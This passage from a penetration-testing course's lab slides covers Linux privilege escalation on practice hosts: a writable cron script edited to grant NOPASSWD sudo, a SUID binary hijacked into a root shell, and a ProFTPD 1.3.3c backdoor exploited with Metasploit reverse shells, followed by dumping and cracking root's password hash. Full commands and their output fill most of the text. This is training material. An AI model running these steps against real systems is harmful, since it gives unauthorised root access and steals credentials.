+student@attackdefense:~$
+
+================================================================================
+PAGE 18
+================================================================================
+
+[1]
+
+student@attackdefense:~$ ls -al
+total 12
+drwxr-xr-x 1 student student 4096 Sep 23  2018 .
+drwxr-xr-x 1 root    root    4096 Sep 23  2018 ..
+-rw------- 1 root    root      26 Sep 23  2018 message
+student@attackdefense:~$ pwd
+/home/student
+
+student@attackdefense:~$ cat message
+cat: message: Permission denied
+
+student@attackdefense:~$ pwd
+/home/student
+
+student@attackdefense:/$ cd /
+student@attackdefense:/$ grep -rnw /usr -e "/home/student/message"
+/usr/local/share/copy.sh:2:cp /home/student/message /tmp/message
+student@attackdefense:/$ ls -al /tmp
+total 12
+drwxrwxrwt 1 root root 4096 Jan  3 00:09 .
+drwxr-xr-x 1 root root 4096 Jan  2 23:40 ..
+-rw-r--r-- 1 root root   26 Jan  3 00:09 message
+student@attackdefense:/$ cat /tmp/message
+Hey!! you are not root :(
+
+student@attackdefense:/$ ls -al /usr/local/share/copy.sh
+-rwxrwxrwx 1 root root 74 Sep 23  2018 /usr/local/share/copy.sh
+student@attackdefense:/$ cat /usr/local/share/copy.sh
+#! /bin/bash
+cp /home/student/message /tmp/message
+chmod 644 /tmp/message
+student@attackdefense:/$
+
+[2]
+
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:/$ printf '#!/bin/bash\necho "student ALL=NOPASSWD:ALL" >> /etc/sudoers' > /usr/local/share/copy.sh
+student@attackdefense:/$ cat /usr/local/share/copy.sh
+#!/bin/bash
+echo "student ALL=NOPASSWD:ALL" >> /etc/sudoers
+student@attackdefense:/$ sudo -l
+Matching Defaults entries for student on attackdefense:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User student may run the following commands on attackdefense:
+    (root) NOPASSWD: /etc/init.d/cron
+    (root) NOPASSWD: ALL
+student@attackdefense:/$ sudo su
+root@attackdefense:/# whaomi
+bash: whaomi: command not found
+root@attackdefense:/# whoami
+root
+root@attackdefense:/# cd /root
+root@attackdefense:~# ls
+flag
+
+[output line cut off at the bottom edge of the window]
+
+
+================================================================================
+PAGE 19
+================================================================================
+
+[1]
+
+[top line cut off at the top edge of the window — ends with "flag" highlighted]
+
+root@attackdefense:~# cat flag
+697914df7a07bb9b718c8ed258150164
+root@attackdefense:~# crontab -l
+*/01 * * * *    sh /usr/local/share/copy.sh
+root@attackdefense:~#
+
+[2]
+
+Exploiting SUID Binaries
+
+In addition to the three main file access permissions (read, write and execute), Linux also
+provides users with specialized permissions that can be utilized in specific situations. One
+of these access permissions is the SUID (Set Owner User ID) permission.
+
+When applied, this permission provides users with the ability to execute a script or binary
+with the permissions of the file owner as opposed to the user that is running the script or
+binary.
+
+SUID permissions are typically used to provide unprivileged users with the ability to run
+specific scripts or binaries with "root" permissions. It is to be noted, however, that the
+provision of elevate privileges is limited to the execution of the script and does not
+translate to elevation of privileges, however, if improperly configured unprivileged users
+can exploit misconfigurations or vulnerabilities within the binary or script to obtain an
+elevated session.
+
+
+================================================================================
+PAGE 20
+================================================================================
+
+[1]
+
+Exploiting SUID Binaries
+
+This is the functionality that we will be attempting to exploit in order to elevate our
+privileges, however, the success of our attack will depend on the following factors:
+
+Owner of the SUID binary — Given that we are attempting to elevate our
+privileges, we will only be exploiting SUID binaries that are owned by the
+"root" user or other privileged users.
+
+Access permissions — We will require executable permissions in order to
+execute the SUID binary.
+
+[2]
+
+student@attackdefense:~$ whoami
+student
+student@attackdefense:~$ groups student
+student : student
+student@attackdefense:~$
+
+
+================================================================================
+PAGE 21
+================================================================================
+
+[1]
+
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$
+student@attackdefense:~$ file welcome
+welcome: setuid ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2,
+for GNU/Linux 3.2.0, BuildID[sha1]=199bc8fd6e66e29f770cdc98ece1b95484f34ffca, not stripped
+student@attackdefense:~$ strings welcome
+/lib64/ld-linux-x86-64.so.2
+libc.so.6
+setuid
+system
+__cxa_finalize
+__libc_start_main
+_ITM_deregisterTMCloneTable
+__gmon_start__
+_ITM_registerTMCloneTable
+greetings
+GCC: (Ubuntu 7.3.0-16ubuntu3) 7.3.8
+crtstuff.c
+deregister_tm_clones
+__do_global_dtors_aux
+completed.7696
+__do_global_dtors_aux_fini_array_entry
+frame_dummy
+__frame_dummy_init_array_entry
+welcome.c
+__FRAME_END__
+__init_array_end
+
+[the strings dump also prints low-level ELF/compiler artefacts that carry no lesson content;
+ only the entries above are reproduced]
+
+[2]
+
+student@attackdefense:~$ rm greetings
+rm: remove write-protected regular file 'greetings'? y
+student@attackdefense:~$ cp /bin/bash greetings
+student@attackdefense:~$ ls
+greetings  welcome
+student@attackdefense:~$ ./welcome
+root@attackdefense:~# id
+uid=0(root) gid=999(student) groups=999(student)
+root@attackdefense:~# whoami
+root
+
+root@attackdefense:~# cat /etc/shadow
+root:*:17764:0:99999:7:::
+daemon:*:17764:0:99999:7:::
+bin:*:17764:0:99999:7:::
+sys:*:17764:0:99999:7:::
+sync:*:17764:0:99999:7:::
+games:*:17764:0:99999:7:::
+man:*:17764:0:99999:7:::
+lp:*:17764:0:99999:7:::
+mail:*:17764:0:99999:7:::
+news:*:17764:0:99999:7:::
+uucp:*:17764:0:99999:7:::
+proxy:*:17764:0:99999:7:::
+www-data:*:17764:0:99999:7:::
+backup:*:17764:0:99999:7:::
+list:*:17764:0:99999:7:::
+irc:*:17764:0:99999:7:::
+gnats:*:17764:0:99999:7:::
+nobody:*:17764:0:99999:7:::
+_apt:*:17764:0:99999:7:::
+student:!:17796::::::
+root@attackdefense:~#
+
+
+================================================================================
+PAGE 22
+================================================================================
+
+[1]
+
+Linux Password Hashes
+
+Linux has multi-user support and as a result, multiple users can access the system
+simultaneously. This can be seen as both an advantage and disadvantage from a security
+perspective, in that, multiple accounts offer multiple access vectors for attackers and therefore
+increase the overall risk of the server.
+
+All of the information for all accounts on Linux is stored in the passwd file located in: /etc/passwd
+
+We cannot view the passwords for the users in the passwd file because they are encrypted and
+the passwd file is readable by any user on the system.
+
+All the encrypted passwords for the users are stored in the shadow file. it can be found in the
+following directory: /etc/shadow
+
+The shadow file can only be accessed and read by the root account, this is a very important
+security feature as it prevents other accounts on the system from accessing the hashed
+passwords.
+
+[2]
+
+Linux Password Hashes
+
+- The passwd file gives us information in regards to the hashing algorithm that is being used and
+  the password hash, this is very helpful as we are able to determine the type of hashing algorithm
+  that is being used and its strength. We can determine this by looking at the number after the
+  username encapsulated by the dollar symbol ($).
+
+| Value | Hashing Algorithm |
+|-------|-------------------|
+| $1    | MD5               |
+| $2    | Blowfish          |
+| $5    | SHA-256           |
+| $6    | SHA-512           |
+
+
+================================================================================
+PAGE 23
+================================================================================
+
+[1]
+
+root@attackdefense:~# nmap -sV 192.44.156.3
+Starting Nmap 7.70 ( https://nmap.org ) at 2022-01-03 01:16 UTC
+Nmap scan report for target-1 (192.44.156.3)
+Host is up (0.000011s latency).
+Not shown: 999 closed ports
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     ProFTPD 1.3.3c
+MAC Address: 02:42:C0:2C:9C:03 (Unknown)
+Service Info: OS: Unix
+
+[2]
+
+Module options (exploit/unix/ftp/proftpd_133c_backdoor):
+
+   Name    Current Setting  Required  Description
+   ----    ---------------  --------  -----------
+   RHOSTS  192.44.156.3     yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT   21               yes       The target port (TCP)
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic
+
+msf5 exploit(unix/ftp/proftpd_133c_backdoor) > exploit
+
+[*] Started reverse TCP double handler on 192.44.156.2:4444
+[*] 192.44.156.3:21 - Sending Backdoor Command
+[*] Accepted the first client connection...
+[*] Accepted the second client connection...
+[*] Command: echo pbyhX6B9ntonv0gj;
+[*] Writing to socket A
+[*] Writing to socket B
+[*] Reading from sockets...
+[*] Reading from socket A
+[*] A: "pbyhX6B9ntonv0gj\r\n"
+[*] Matching...
+[*] B is input...
+[*] Command shell session 1 opened (192.44.156.2:4444 -> 192.44.156.3:44088) at 2022-01-03 01:18:37 +0000
+
+
+================================================================================
+PAGE 24
+================================================================================
+
+[1]
+
+ Id  Name         Type         Information                                                Connection
+ --  ----         ----         -----------                                                ----------
+ 1   shell        cmd/unix     192.44.156.2:4444 -> 192.44.156.3:44088 (192.44.156.3)
+
+msf5 exploit(unix/ftp/proftpd_133c_backdoor) > sessions -u 1
+[*] Executing 'post/multi/manage/shell_to_meterpreter' on session(s): [1]
+[*] Upgrading session ID: 1
+[*] Starting exploit/multi/handler
+[*] Started reverse TCP handler on 192.44.156.2:4433
+[*] Sending stage (980808 bytes) to 192.44.156.3
+[*] Meterpreter session 2 opened (192.44.156.2:4433 -> 192.44.156.3:34636) at 2022-01-03 01:19:28 +0000
+[-] Error: Unable to execute the following command: "echo -n f0VMRgEBAQAAAAAAAAAAAATAAWABAAAAVTAECDQAAAAA...
+    [long base64-encoded stager payload written to /tmp/BZmtE.b64, decoded with base64/openssl/python/perl
+     and executed from /tmp/RUSkv]
+[-] Output: "[1] 38"
+
+msf5 exploit(unix/ftp/proftpd_133c_backdoor) > sessions
+
+Active sessions
+
+ Id  Name         Type                        Information                                                Connection
+ --  ----         ----                        -----------                                                ----------
+ 1   shell        cmd/unix                    192.44.156.2:4444 -> 192.44.156.3:44088 (192.44.156.3)
+ 2   meterpreter  x86/linux                   no-user @ victim-1 (uid=0, gid=0, euid=0, egid=0) @ 192.44.156.3
+                                              192.44.156.2:4433 -> 192.44.156.3:34636 (192.44.156.3)
+
+msf5 exploit(unix/ftp/proftpd_133c_backdoor) >
+
+[2]
+
+[search results table scrolled up — the left edge of every row is cut off by the window]
+
+ Id  Name                                                     Rank    Check  Description
+ --  ----                                                     ----    -----  -----------
+ 11  post/osx/gather/hashdump                                 normal  No     OS X Gather Mac OS X Password Hash Collector
+ 12  post/solaris/gather/hashdump                             normal  No     Solaris Gather Dump Password Hashes for Solaris Systems
+ 13  post/windows/gather/credentials/domain_hashdump          normal  No     Windows Domain Controller Hashdump
+ 14  post/windows/gather/credentials/mcafee_vse_hashdump      normal  No     McAfee Virus Scan Enterprise Password Hashes Dump
+ 15  post/windows/gather/credentials/mssql_local_hashdump     normal  No     Windows Gather Local SQL Server Hash Dump
+ 16  post/windows/gather/hashdump                             normal  No     Windows Gather Local User Account Password Hashes (Registry)
+ 17  post/windows/gather/smart_hashdump                       normal  No     Windows Gather Local and Domain Controller Account Password Hashes
+
+msf5 exploit(unix/ftp/proftpd_133c_backdoor) > use post/linux/gather/hashdump
+msf5 post(linux/gather/hashdump) > show options
+
+Module options (post/linux/gather/hashdump):
+
+   Name     Current Setting  Required  Description
+   ----     ---------------  --------  -----------
+   SESSION                   yes       The session to run this module on.
+
+msf5 post(linux/gather/hashdump) > set SESSION 2
+SESSION => 2
+msf5 post(linux/gather/hashdump) > run
+
+[+] root:$6$sgewtGbw$ihhoUYASuXTh7Dmw0adpC7a3fBGkf9hkOQCfFBQRMIF8/0w6g/Mh4jMWJ0yEFiZyqVQhZ4.vuS8XOyq.hLQBb.:0:0:root:/root:/bin/bash
+[+] Unshadowed Password File: /root/.msf4/loot/20220103012145_default_192.44.156.3_linux.hashes_904582.txt
+[*] Post module execution completed
+msf5 post(linux/gather/hashdump) >
+
+
+================================================================================
+PAGE 25
+================================================================================
+
+[1]
+
+nmap --script vuln -p 21 demo.ine.local
+
+root@INE~# nmap --script vuln -p 21 demo.ine.local
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2024-07-10 08:38 IST
+Nmap scan report for demo.ine.local (192.70.114.3)
+Host is up (0.000029s latency).
+
+PORT   STATE SERVICE
+21/tcp open  ftp
+
+| ftp-proftpd-backdoor:
+|   This installation has been backdoored.
+|   Command: id
+|_  Results: uid=0(root) gid=0(root) groups=0(root),65534(nogroup)
+MAC Address: 02:42:C0:46:72:03 (Unknown)
+
+Nmap done: 1 IP address (1 host up) scanned in 7.26 seconds
+
+The target proftpd installation has been running a backdoored version.
+
+[2]
+
+msfconsole -q
+use exploit/unix/ftp/proftpd_133c_backdoor
+set payload payload/cmd/unix/reverse
+set RHOSTS demo.ine.local
+set LHOST 192.70.114.2
+exploit -z
+
+root@INE~# msfconsole -q
+msf6 > use exploit/unix/ftp/proftpd_133c_backdoor
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) > set payload payload/cmd/unix/reverse
+payload => cmd/unix/reverse
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) > set RHOSTS demo.ine.local
+RHOSTS => demo.ine.local
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) > set LHOST 192.70.114.2
+LHOST => 192.70.114.2
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) > exploit -z
+
+[*] Started reverse TCP double handler on 192.70.114.2:4444
+[*] 192.70.114.3:21 - Sending Backdoor Command
+[*] Accepted the first client connection...
+[*] Accepted the second client connection
+[*] Command: echo 7UJq2uIzCtAPFRDQ;
+[*] Writing to socket A
+[*] Writing to socket B
+[*] Reading from sockets...
+[*] Reading from socket A
+[*] A: "7UJq2uIzCtAPFRDQ\r\n"
+[*] Matching...
+[*] B is input...
+[*] Command shell session 1 opened (192.70.114.2:4444 -> 192.70.114.3:55328) at 2024-07-10 08:41:02 +0530
+[*] Session 1 created in the background.
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) >
+
+
+================================================================================
+PAGE 26
+================================================================================
+
+[1]
+
+use post/linux/gather/hashdump
+set SESSION 1
+exploit
+
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) >
+
+msf6 exploit(unix/ftp/proftpd_133c_backdoor) > use post/linux/gather/hashdump
+msf6 post(linux/gather/hashdump) > set SESSION 1
+SESSION => 1
+msf6 post(linux/gather/hashdump) > exploit
+
+[!] SESSION may not be compatible with this module
+[!]  * incompatible session platform: unix. This module works with: Linux.
+[+] root:$6$sgewtGbw$ihhoUYASuXTh7Dmw0adpC7a3fBGkf9hkOQCfFBQRMIF8/0w6g/Mh4jMWJ0yEFiZyqVQhZ4.vuS8XOyq.hLQBb.:0:0:root:/root:/bin/bash
+[+] Unshadowed Password File: /root/.msf4/loot/20240710084143_default_192.70.114.3_linux.hashes_648201.txt
+[+] Post module execution completed
+
+msf6 post(linux/gather/hashdump) >
+
+Step 8: Run the provided auxiliary module to find the plain text password of the root user.
+
+Command:
+use auxiliary/analyze/crack_linux
+set SHA512 true
+run
+
+msf6 post(linux/gather/hashdump) >
+
+msf6 post(linux/gather/hashdump) > use auxiliary/analyze/crack_linux
+msf6 auxiliary(analyze/crack_linux) > set SHA512 true
+SHA512 => true
+msf6 auxiliary(analyze/crack_linux) > run
+
+[*] No md5crypt found to crack
+[*] No descrypt found to crack
+[*] No bsdicrypt found to crack
+Created directory: /root/.john
+[+] john Version Detected: 1.9.0-jumbo-1+bleeding-aec1328d6c 2021-11-02 10:45:52 +0100 OMP
+[+] Wordlist file written out to /tmp/jtrtmp20240710-1176-ke8n2j
+[*] Checking sha512crypt hashes already cracked...
+[*] Cracking sha512crypt hashes in single mode
+[*] Cracking Command: /usr/sbin/john --session=YSQSjemh --no-log --config=/usr/share/metasploit-framework/data/jtr/john.conf --pot=/root/.ms
+f4/john.pot --format=sha512crypt --wordlist=/tmp/jtrtmp20240710-1176-ke8n2j --rules=single /tmp/hashes_sha512crypt_20240710-1176-poxhnp
+
+Using default input encoding: UTF-8
+Will run 16 OpenMP threads
+Press Ctrl-C to abort, or send SIGUSR1 to john process for status
+1g 0:00:00:01 DONE (2024-07-10 08:42) 0.6993g/s 1432p/s 1432c/s 1432C/s 1qwerty..daniela
+Use the "show" option to display all of the cracked passwords reliably
+Session completed.
+
+[+] Cracked Hashes
+
+DB ID  Hash Type     Username  Cracked Password  Method
+-----  ---------     --------  ----------------  ------
+1      sha512crypt   root      password          Single
+
+[*] Auxiliary module execution completed
+msf6 auxiliary(analyze/crack_linux) >
